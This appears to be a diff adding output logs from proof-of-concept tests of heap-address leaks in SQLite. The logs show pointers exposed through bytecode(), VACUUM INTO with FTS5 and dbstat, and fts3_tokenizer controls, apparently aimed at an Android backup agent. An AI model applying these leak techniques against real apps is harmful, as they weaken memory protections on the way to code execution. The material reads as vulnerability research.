@@ -1,0 +1,35 @@
+== 1. bytecode() : p4 'vtab:%p' en SQL (CLI, en memoire) ==
+1|VOpen|vtab:648C7EB7A818
+rt|vtab:61D61C30A8D8
+dbstat|vtab:61D61C314808
+== 2. fuite via VACUUM (connexion READONLY neuve) : FTS5 -> hex du Fts5Table* ==
+VACUUM main INTO '/tmp/heap-leak-pocs/vtab_out.db': rc=0 extended=0 err=(none)
+1|'00005C17B23DDCE8'
+2|1
+1|'00005806A3AC4CE8'
+2|1
+== 3. variante sans table FTS (dbstat) : valeur brute vtab:... ==
+VACUUM main INTO '/tmp/heap-leak-pocs/dbstat_out.db': rc=0 extended=0 err=(none)
+1|'vtab:5A6354527D18'
+2|'1'
+== 4. variante arithmetique (+0x40) en SQL dans la meme requete ==
+VACUUM main INTO '/tmp/heap-leak-pocs/arith_out.db': rc=0 extended=0 err=(none)
+1|'000060C8F21C2C98'
+2|1
+== 5. controle fts3_tokenizer : flag ON (defaut) ==
+VACUUM main INTO '/tmp/heap-leak-pocs/tok_on_out.db': rc=0 extended=0 err=(none)
+1|'004B4E12B8560000'
+2|1
+== 6. controle fts3_tokenizer : flag OFF (comme BackupAgent2, Test C1) ==
+db_config ENABLE_FTS3_TOKENIZER=0 -> cur=0
+VACUUM main INTO '/tmp/heap-leak-pocs/tok_off_out.db': rc=0 extended=0 err=(none)
+1|''
+2|1
+-- forme 2 arguments, flag OFF :
+db_config ENABLE_FTS3_TOKENIZER=0 -> cur=0
+VACUUM main INTO '/tmp/heap-leak-pocs/tok2_out.db': rc=1 extended=1 err=fts3tokenize disabled
+Parse error near line 3: no such table: pwn
+-- argument lie (?) a la 1re forme, flag OFF :
+db_config ENABLE_FTS3_TOKENIZER=0 -> cur=0
+VACUUM main INTO '/tmp/heap-leak-pocs/tok3_out.db': rc=1 extended=1 err=unknown tokenizer: 
+Parse error near line 3: no such table: pwn
